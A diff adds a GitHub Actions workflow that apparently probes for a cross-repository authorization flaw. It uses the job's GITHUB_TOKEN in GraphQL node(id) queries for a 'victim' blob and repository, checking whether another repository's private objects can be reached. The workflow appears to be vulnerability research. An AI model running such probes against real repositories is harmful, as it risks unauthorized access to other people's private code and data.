@@ -1,0 +1,21 @@
+name: a7-hunt5
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: GraphQL victim blob node-id cross-repo authz with GITHUB_TOKEN
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set +e
+          echo "A7_EPOCH=1798393668"
+          echo "=== GraphQL node(id) victim blob with GITHUB_TOKEN ==="
+          curl -sS -H "Authorization: Bearer $GH_TOKEN" -H "Content-Type: application/json" -d '{"query":"query { victimBlob: node(id: \"B_kwDOWj7-jdoAKDRhMDgyMjY5MmJjYTAzMzEzZjc0YWYzZTM2MGFjNTAwYTYxMmJmNGE\") { ... on Blob { oid byteSize } } }"}' https://api.github.com/graphql
+          echo
+          echo "=== GraphQL node(id) victim repo with GITHUB_TOKEN (repeat) ==="
+          curl -sS -H "Authorization: Bearer $GH_TOKEN" -H "Content-Type: application/json" -d '{"query":"query { victimRepo: node(id: \"R_kgDOWj7-jQ\") { ... on Repository { name isPrivate } } }"}' https://api.github.com/graphql
+          echo
